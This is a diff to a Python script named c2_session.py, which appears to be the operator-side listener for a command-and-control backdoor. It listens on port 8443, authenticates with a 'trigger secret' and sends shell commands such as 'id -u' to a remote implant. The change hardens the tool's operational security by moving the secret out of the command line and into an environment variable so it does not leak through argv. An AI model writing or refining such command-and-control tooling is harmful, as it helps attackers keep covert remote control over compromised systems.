@@ -20,6 +20,7 @@ send=1, recv=0.
 Usage:
   c2_session.py --listen 8443 --secret 'TRIGGER_SECRET'
   c2_session.py --listen 8443 --secret S --auto-cmd 'id -u'   # smoke test
+  TRIGGER_SECRET=S c2_session.py --listen 8443               # preferred (no argv leak)
 """
 import argparse
 import os
@@ -190,20 +191,22 @@ def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--listen", type=int, default=8443)
     ap.add_argument("--bind", default="0.0.0.0")
-    ap.add_argument("--secret", default=os.environ.get("TRIGGER_SECRET", ""))
+    ap.add_argument("--secret", default=None,
+                    help="prefer TRIGGER_SECRET env; this flag is visible in argv")
     ap.add_argument("--auto-cmd", default=None,
                     help="send this once, print output, exit (test mode)")
     ap.add_argument("--timeout", type=float, default=15.0)
     a = ap.parse_args()
 
-    if not a.secret:
+    secret_str = a.secret or os.environ.get("TRIGGER_SECRET", "")
+    if not secret_str:
         sys.exit("--secret or TRIGGER_SECRET required")
     if a.auto_cmd is not None and len(a.auto_cmd.encode()) + 1 > 4096:
         sys.exit("--auto-cmd must be <= 4095 bytes (frame cap, newline included)")
-    if os.environ.get("TRIGGER_SECRET", "") != a.secret:
+    if a.secret:
         print("[!] --secret is visible in argv; prefer TRIGGER_SECRET",
               file=sys.stderr)
-    secret = (a.secret + "0" * 32).encode()[:32]
+    secret = (secret_str + "0" * 32).encode()[:32]
 
     srv = socket.socket()
     srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
